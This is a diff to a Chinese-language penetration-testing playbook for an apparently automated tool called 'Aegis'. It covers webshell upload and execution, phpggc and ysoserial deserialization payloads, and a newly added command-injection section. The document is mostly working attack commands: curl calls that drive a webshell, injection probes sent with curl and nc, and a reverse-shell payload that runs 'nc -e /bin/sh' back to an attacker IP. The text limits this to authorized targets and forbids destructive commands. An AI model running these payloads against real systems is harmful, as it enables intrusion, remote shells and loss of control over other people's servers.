@@ -1,4 +1,5 @@
-# Web 文件链与模板/反序列化 RCE — 实战手册
+# Web 文件链与模板/反序列化 RCE — 实战手册 (web-rce)
+> 维护说明：本手册为 Aegis 通用战术参考，命令以本机 Kali 工具链实测为准；修改请同步 SKILL.md 索引与 docs/designs/60-常规渗透测试技能缺漏审计与参考库补全方案.md。
 
 > 占位符：`<HOST>` `<PORT>` `<URL>` `<UPLOAD_PATH>` `<PARAM>` `<SHELL_PATH>`。所有写文件/投毒动作仅限授权目标，验证后立即清理。
 
@@ -40,7 +41,7 @@ AddType application/x-httpd-php .aegis
 ### 3. 验证判据 (Oracle)
 - 上传响应泄露可访问 URL/路径；
 - 访问该 URL 返回 `AEGIS_MARK`（说明被当脚本执行），或 `?c=id` 返回 `uid=`；
-- 仅「上传成功」或「200」不构成 getshell。
+- 仅「上传成功」或「200」不构成 webshell 执行成功。
 
 ### 4. 注意事项与限制
 - 目录不可访问时，先找同站点静态目录/下载接口映射；
@@ -249,7 +250,7 @@ phpggc Monolog/RCE1 system 'id' 2>/dev/null > /tmp/phpggc.txt
 phpggc -p phar -o /tmp/evil.phar Monolog/RCE1 system 'id' 2>/dev/null   # 生成 phar 用于文件操作触发
 ```
 
-注意：`phpggc` 在 PHP 8.4 下会向 stderr 打 deprecation 警告，**必须 `2>/dev/null`** 再取序列化串；`ysoserial` 已在包装器中加 `--add-opens`，可直接调用。
+注意：`phpggc` 在 PHP 8.4 下会向 stderr 打 deprecation 警告，**必须 `2>/dev/null`** 再取序列化串；`ysoserial` 包装器**优先使用 Java 11**（原始目标运行时），缺失时回退默认 JDK 并加 `--add-opens`。已验证 `URLDNS/CommonsCollections1/5/6/CommonsBeanutils1/Spring1` 可正常生成。
 
 ### 3. 验证判据 (Oracle)
 - 提交篡改后的序列化数据，服务端行为改变（延迟/报错/带外命中）；
@@ -276,10 +277,8 @@ curl -s -m 8 "http://<HOST>:<PORT>/<SHELL_PATH>?c=id"
 # 2) 若被 WAF 拦，改参数名/编码一次即止
 curl -s -m 8 "http://<HOST>:<PORT>/<SHELL_PATH>?cmd=id"
 
-# 3) 固化通道（优先 SSH 公钥；无 SSH 则反弹 Shell）
-ssh-keygen -t ed25519 -N '' -f /tmp/aegis_key -q
-# 通过 webshell 追加公钥后验证：
-ssh -i /tmp/aegis_key -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null <USER>@<HOST> -p <PORT> 'id'
+# 3) 固化通道：统一按 web-inspect#channel-consolidation 执行（SSH 公钥优先，无 SSH 再反弹 Shell）
+#    本手册不重复生成密钥，避免 -N 引号与密钥路径漂移
 
 # 4) 清理
 curl -s -m 8 "http://<HOST>:<PORT>/<SHELL_PATH>?c=rm%20-f%20<ABS_PATH>"
@@ -293,3 +292,40 @@ curl -s -m 8 "http://<HOST>:<PORT>/<SHELL_PATH>?c=rm%20-f%20<ABS_PATH>"
 - webshell 命名避免明显特征，但**不要**伪装成系统文件（清理困难）；
 - 验证完成后必须删除脚本与上传的辅助文件，报告中注明清理动作；
 - 同一个 shell 不要反复上传多个变体，避免触发文件监控告警。
+
+---
+
+## 操作系统命令注入与参数拼接测试 (OS Command Injection / RCE) <a id="command-injection"></a>
+`[ExpeL Confidence: 3 | Hits: 1]`
+
+### 1. 适用场景
+- Web 接口或自定义 TCP 文本协议接口（如管理终端、查看文件/网络诊断端点）接收参数并在后台调用系统 Shell 执行；
+- 后端缺乏严格白名单校验或参数未转义，直接拼接到 `system()`、`exec()` 或 `popen()` 中。
+
+### 2. 标准探测作业流 (SOP)
+1. **多重分隔符与拼接探针**：
+   在参数后尝试经典 Shell 拼接符，测试是否触发第二条命令执行：
+   ```bash
+   # Web 接口探针（分号、管道符、逻辑与/或、子 Shell）
+   curl -s -i "http://<TARGET_HOST>:<PORT>/endpoint?file=test;id;"
+   curl -s -i "http://<TARGET_HOST>:<PORT>/endpoint?file=test|id"
+   curl -s -i "http://<TARGET_HOST>:<PORT>/endpoint?file=test\$(id)"
+
+   # 自定义网络协议 / 原始端口探针 (通过 nc 管道发送单行注入)
+   printf "VIEW test.txt; id;\n" | nc -w 3 <TARGET_HOST> <PORT>
+   printf "DEBUG\nVIEW notes.txt; id;\n" | nc -w 3 <TARGET_HOST> <PORT>
+   ```
+2. **反向 Shell 验证与非交互命令回显**：
+   若无直接回显（盲注），通过带外回连或端口监听验证执行：
+   ```bash
+   # 测试带外连通性
+   printf "VIEW test.txt; nc -e /bin/sh <ATTACKER_IP> <PORT>;\n" | nc -w 3 <TARGET_HOST> <PORT>
+   ```
+
+### 3. 验证判据 (Oracle)
+- 响应报文中明确返回操作系统凭据特征：如 `uid=[0-9]+.*gid=[0-9]+`，或操作系统版本、当前用户名（`whoami`）。
+
+### 4. 作业红线
+- 严禁执行具有破坏性、覆盖性或不可逆的命令（如 `rm`、`mkfs`、系统关机重启等）；探测必须以只读命令（`id`, `whoami`, `uname -a`）为唯一验收标准。
+
+---
